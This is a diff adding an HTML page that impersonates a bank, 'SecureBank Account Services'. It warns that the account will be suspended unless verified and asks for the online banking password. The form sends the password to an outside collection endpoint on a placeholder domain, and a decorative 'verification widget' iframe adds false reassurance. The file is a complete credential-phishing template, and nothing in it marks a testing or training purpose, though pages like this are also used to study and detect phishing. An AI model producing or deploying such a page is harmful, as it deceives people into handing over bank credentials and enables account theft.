@@ -1,0 +1,24 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Security Verification Required</title>
+  <style>
+    body { font-family: sans-serif; background: #eef3ff; margin: 3rem; }
+    .brand { color: #0a3d91; font-weight: bold; font-size: 1.4rem; }
+    .panel { border: 1px solid #9bb7e8; padding: 1.5rem; max-width: 34rem; }
+    .warning { color: #a40000; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <div class="brand">SecureBank Account Services</div>
+  <div class="panel">
+    <p class="warning">Your account will be suspended unless you verify it now.</p>
+    <form action="https://example.invalid/collect" method="post">
+      <label>Online banking password <input type="password" name="password"></label>
+      <button type="submit">Verify account</button>
+    </form>
+    <iframe title="verification widget" srcdoc="<p>Protected verification widget</p>"></iframe>
+  </div>
+</body>
+</html>
